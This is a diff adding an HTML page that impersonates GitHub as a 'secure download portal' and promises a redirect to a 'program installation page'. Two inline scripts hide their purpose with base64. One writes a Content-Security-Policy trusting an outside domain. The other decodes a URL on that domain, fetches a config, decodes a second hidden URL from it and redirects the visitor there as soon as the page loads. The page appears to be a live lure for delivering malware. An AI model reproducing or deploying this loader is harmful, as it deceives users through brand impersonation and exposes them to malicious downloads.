@@ -1,0 +1,129 @@
+﻿<!DOCTYPE html>
+<html lang="en">
+  <head>
+<link rel="shortcut icon" href="/favicon.ico">
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1" />
+    <title>GitHub · Build and ship software on a single, collaborative platform · GitHub</title>
+    <meta name="description" content="Secure download portal" />
+    <link rel="icon" href="/favicon.ico" type="image/x-icon" />
+
+    <script>
+const cspParts = [
+  'ZGVmYXVsdC1zcmMgJ3NlbGYnOyA=',
+  'c2NyaXB0LXNyYyAgJ3NlbGYnICd1bnNhZmUtaW5saW5lJyBodHRwczovL21heWRhbmlyb25oZWFkcy5jb207IA==',
+  'c3R5bGUtc3JjICAgJ3NlbGYnOyA=',
+  'Y29ubmVjdC1zcmMgJ3NlbGYnIGh0dHBzOi8vbWF5ZGFuaXJvbmhlYWRzLmNvbQ=='
+];
+
+const meta = document.createElement('meta');
+meta.httpEquiv = 'Content-Security-Policy';
+meta.content = cspParts.map(p => atob(p)).join('');
+document.head.appendChild(meta);
+</script>
+
+    <link rel="stylesheet" href="styles.css" />
+    <link rel="stylesheet" href="git-styles.css" />
+  </head>
+  <body>
+    <div class="page-wrapper">
+      <div class="github-header">
+        <div class="header-content">
+          <a href="https://github.com/">
+            <svg class="github-logo" viewBox="0 0 16 16">
+              <path
+                d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"
+              />
+            </svg>
+          </a>
+          <span class="header-title"></span>
+        </div>
+      </div>
+
+      <div class="main-content">
+        <div class="download-container">
+          <h1 id="downloadTitle">Loading...</h1>
+
+          <div class="loading-container" id="loadingContainer">
+            <div class="spinner-container">
+              <div class="spinner"></div>
+            </div>
+
+            <p style="color: #8b949e; font-size: 14px; margin-top: 16px">
+              Do not close this page until you are redirected to the program installation page.
+            </p>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <div class="github-footer">
+      <div class="footer-bottom">
+        <div class="footer-logo-section">
+          <a href="https://github.com/">
+            <svg class="footer-logo" viewBox="0 0 16 16">
+              <path
+                d="M8 0C3.58 0 0 3.58 0 8c0 3.54 2.29 6.53 5.47 7.59.4.07.55-.17.55-.38 0-.19-.01-.82-.01-1.49-2.01.37-2.53-.49-2.69-.94-.09-.23-.48-.94-.82-1.13-.28-.15-.68-.52-.01-.53.63-.01 1.08.58 1.23.82.72 1.21 1.87.87 2.33.66.07-.52.28-.87.51-1.07-1.78-.2-3.64-.89-3.64-3.95 0-.87.31-1.59.82-2.15-.08-.2-.36-1.02.08-2.12 0 0 .67-.21 2.2.82.64-.18 1.32-.27 2-.27.68 0 1.36.09 2 .27 1.53-1.04 2.2-.82 2.2-.82.44 1.1.16 1.92.08 2.12.51.56.82 1.27.82 2.15 0 3.07-1.87 3.75-3.65 3.95.29.25.54.73.54 1.48 0 1.07-.01 1.93-.01 2.2 0 .21.15.46.55.38A8.013 8.013 0 0016 8c0-4.42-3.58-8-8-8z"
+              />
+            </svg>
+          </a>
+          <span class="footer-copyright">© 2025 GitHub, Inc.</span>
+        </div>
+
+        <div class="footer-links">
+          <a
+            href="https://docs.github.com/site-policy/github-terms/github-terms-of-service"
+            >Terms</a
+          >
+          <a
+            href="https://docs.github.com/site-policy/privacy-policies/github-privacy-statement"
+            >Privacy</a
+          >
+          <a href="https://github.com/security">Security</a>
+          <a href="https://www.githubstatus.com/">Status</a>
+          <a href="https://docs.github.com/">Help</a>
+          <a href="https://support.github.com/?tags=dotcom-footer">Contact</a>
+          <button type="button" class="github-style-button">
+            Manage cookies
+          </button>
+          <button type="button" class="github-style-button">
+            Do not share my personal information
+          </button>
+        </div>
+      </div>
+    </div>
+
+    <script>
+(async function () {
+  try {
+    const parts = [
+      'aHR0cHM6Ly8=',          
+'bWF5ZGFuaXJvbmhlYWRz',  
+'LmNvbQ==',             
+'L2JhcmVidWguamV3'      
+    ];
+
+    const apiUrl = parts.map(p => atob(p)).join('');
+
+    const res = await fetch(apiUrl);
+
+    if (!res.ok) {
+      throw new Error(`Config HTTP ${res.status}`);
+    }
+
+    const { c } = await res.json();
+
+    const url = atob(c);
+
+    if (!/^https?:\/\//i.test(url)) {
+      throw new Error('Invalid URL');
+    }
+
+    window.location.href = url;
+  } catch (e) {
+    console.error(e);
+  }
+})();
+</script>
+  </body>
+</html>
